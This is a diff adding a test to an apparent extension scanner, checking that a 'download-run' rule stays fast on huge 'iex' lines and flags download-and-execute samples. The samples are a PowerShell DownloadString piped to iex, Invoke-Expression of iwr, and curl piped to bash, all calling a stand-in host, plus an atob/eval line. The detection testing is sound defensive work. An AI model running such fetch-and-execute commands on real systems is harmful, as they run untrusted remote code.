@@ -455,3 +455,14 @@ def test_encoded_run_rule_stays_fast_on_lines_full_of_decoding_calls(mx, tmp_pat
     assert time.monotonic() - t < 3 and "encoded-run" not in _codes(r)
     r = community.report(_ext(tmp_path, {"b.js": "x = atob(s); eval(x)\n"}, name="runs"))
     assert "encoded-run" in _codes(r, "danger")
+
+
+def test_download_run_rule_stays_fast_on_lines_full_of_iex(mx, tmp_path):
+    import time
+    t = time.monotonic()
+    r = community.report(_ext(tmp_path, {"a.txt": ("iex " * 499 + "\n") * 500}))      # ~1 MB, no download: took 12 s
+    assert time.monotonic() - t < 3 and "download-run" not in _codes(r)
+    for line in ("iex (New-Object Net.WebClient).DownloadString('https://e.example.net/a')",
+                 "Invoke-Expression (iwr https://e.example.net/a)", "curl -s https://e.example.net/i.sh | bash"):
+        r = community.report(_ext(tmp_path, {"a.txt": line + "\n"}, name=f"runs{len(line)}"))
+        assert "download-run" in _codes(r, "danger"), line
